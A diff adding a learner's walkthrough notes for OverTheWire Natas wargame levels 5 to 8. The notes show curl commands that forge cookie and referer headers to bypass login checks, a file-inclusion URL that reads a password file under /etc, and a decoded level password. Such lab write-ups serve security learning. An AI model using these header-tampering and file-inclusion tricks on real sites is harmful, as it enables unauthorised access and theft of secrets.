@@ -27,4 +27,33 @@ For the solution, you will need to manually specify the "Authorization" and "Ref
 The command:
 curl http://natas4.natas.labs.overthewire.org -H "Authorization: Basic (insert jumble of characters)" -H "Referer: http://natas5.natas.labs.overthewire.org"
 
-#### Natas 5
+#### Natas5
+Similar concept to Natas4, use the [[curl]] command to adjust the request headers. Use the browser to log in and grab the Authorization key and adjust "Cookie: loggedin=0"
+The command:
+curl "http://natas5.natas.labs.overthewire.org" -H "Authorization: Basic (key)" -H "Cookie: loggedin=1"
+
+#### Natas6
+Following the link to the sourcecode will show where the file containing the requested secret password is stored.
+http://natas6.natas.labs.overthewire.org/includes/secret.inc
+
+#### Natas7
+Observe how the link changes when the blue refs are followed. 
+ending in: index.php?page=home
+Given: "hint: password for webuser natas8 is in /etc/natas_webpass/natas8"
+The link can be changed to:
+index.php?page=/etc/natas_webpass/natas8
+To manually search through the contents available to the website
+
+#### Natas8
+Viewing the source code shows:
+$encodedSecret = "3d3d516343746d4d6d6c315669563362";
+function encodeSecret($secret) {
+    return bin2hex(strrev(base64_encode($secret)));
+}
+
+Run this line in an interactive PHP shell
+php > echo base64_decode(strrev(hex2bin($encodedSecret)));
+oubWYf2kBq
+This is the secret to submit
+
+#### Natas9
